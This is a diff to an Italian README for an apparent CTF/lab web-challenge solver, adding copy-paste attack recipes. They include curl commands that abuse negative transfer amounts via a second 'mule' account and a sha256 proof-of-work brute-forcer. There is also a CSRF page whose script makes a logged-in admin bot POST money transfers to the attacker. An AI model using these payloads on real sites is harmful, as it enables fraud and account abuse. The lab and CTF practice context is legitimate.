@@ -106,21 +106,59 @@ imposto `A="$U/buy.php"`; provo l'oggetto `id=2` (quello "premium") col prezzo a
 - **Più varianti:** i blocchi provano già più payload; se nessuno funziona, passa alla tipologia
   successiva della tabella.
 
-### Classi NON auto-risolvibili (il solver le riconosce e ti guida passo-passo)
+### Classi NON auto-risolvibili (il solver automatizza il massimo + ricetta meccanica)
 
 Quando l'automatico non trova la flag e la pista in cima è **"Logica di business / gate"**, sei
-in una classe che nessun tool non-IA chiude da solo: il solver la riconosce e stampa una **ricetta
-pulita e numerata**, automatizzando ciò che può.
+in una classe che nessun tool non-IA chiude da solo. Il solver automatizza ciò che può e stampa
+una ricetta numerata; qui i passi meccanici copia-incolla.
 
-- **Logica importi** (bank/shop/voting): prova già negativo/zero/overflow/race e stampa la risposta
-  del server per ognuno. Se blocca il bonifico a te stesso → registra un 2° conto come destinatario.
-  Race/doppia spesa: `./solver race '<url-form>'`.
-- **Gate Proof-of-Work**: il solver riconosce lo schema `sha256` (nonce che *finisce*/*inizia* col
-  prefisso, o hashcash) e lo risolve dal vivo.
-- **OOB "un bot visita il tuo link"** (serve un tuo host raggiungibile): avvia `python3 -m http.server
-  8000`, esponilo (IP del lab o un tunnel), poi **un solo comando** fa login + POW + invio URL:
-  `./solver oob '<sito>' http://TUO_HOST:8000/x`. Il bot aprirà il link → dai log ricavi cookie/flag,
-  o la tua pagina fa una CSRF/XSS. I passi 2-3 restano tuoi perché richiedono la tua infrastruttura.
+**Logica importi** (bank/shop/voting): il solver prova già negativo/zero/overflow/race e stampa la
+risposta del server per ognuno. Se blocca il bonifico **a te stesso**, registra un 2° conto e manda
+a quello un importo **negativo** (spesso accredita il mittente):
+
+```bash
+curl -s -c m.jar "$U/signup" --data-urlencode 'username=mule' --data-urlencode 'password=pw1234'
+curl -s -c m.jar "$U/login"  --data-urlencode 'username=mule' --data-urlencode 'password=pw1234'
+curl -s -b m.jar "$U/sendmoney" --data-urlencode 'to=IL_TUO_UTENTE' --data-urlencode 'amount=-1000' --data-urlencode 'description=x'
+```
+
+Race/doppia spesa: `./solver race '<url-form>'`.
+
+**Gate Proof-of-Work** (devi risolverlo prima di inviare il form): il solver riconosce `sha256`
+(nonce che *finisce*/*inizia* col prefisso, o hashcash) e lo risolve dal vivo. A mano, col prefisso
+di N hex che la pagina mostra:
+
+```bash
+PFX=abcde   # <-- il prefisso mostrato (cambia ogni volta: rileggilo)
+python3 -c "import hashlib,itertools
+for n in itertools.count():
+    if hashlib.sha256(str(n).encode()).hexdigest().endswith('$PFX'): print(n); break"
+```
+
+**OOB "un bot (admin) apre il tuo link"**: serve un tuo host che il bot raggiunga **in http** — se
+la challenge è `http://`, una pagina `https://` (tunnel) che posta verso http è **bloccata dal
+browser (mixed content)**. La CSRF (non la CSP) è la via: il bot è loggato, la tua pagina gli fa
+fare un'azione sensibile (bonifico) verso di te.
+
+*Nel LAB* (tu e il bot sulla stessa rete) — 3 passi:
+
+```bash
+# 1) pagina CSRF (metti CHALLENGE e il TUO utente). Prova piu' importi: il primo <= saldo passa.
+cat > index.html <<'EOF'
+<script>for (const a of [1000000,100000,10000,1000,100])
+  fetch("http://CHALLENGE/sendmoney",{method:"POST",mode:"no-cors",credentials:"include",
+    headers:{"Content-Type":"application/x-www-form-urlencoded"},
+    body:"to=IL_TUO_UTENTE&amount="+a+"&description=cv"});</script>
+EOF
+# 2) servila in http sul tuo IP di rete
+python3 -m http.server 8000
+# 3) (altro terminale) login + POW + invio URL, tutto in uno:
+./solver oob 'http://CHALLENGE/' http://TUO_IP_LAN:8000/
+```
+
+Quando il bot apre il link esegue il bonifico → ricontrolli il tuo saldo: la flag è lì.
+*Da casa* (dietro NAT) serve una **VPS** che serva lo stesso `index.html` **in http**; stesso
+`./solver oob` con l'URL http della VPS. Un tunnel **https** non va (mixed content).
 
 ---
 
@@ -385,5 +423,5 @@ subito, senza dipendere da tool esterni. Da TUI: menu principale → **3** (SCEN
 | 4 | GraphQL | introspection dello schema + dump dei campi |
 | 5 | SQLi blind | estrazione char-by-char (boolean/time) con oracolo da adattare |
 | 6 | Race condition | stessa azione in parallelo (doppio riscatto, voto multiplo) |
-| 7 | CSRF PoC | pagina HTML auto-submit |
+| 7 | CSRF / OOB (bot admin apre il tuo link) | pagina che fa agire il bot verso di te + ricetta lab |
 | 8 | Deserializzazione | placeholder richiesta + guida alla gadget chain |
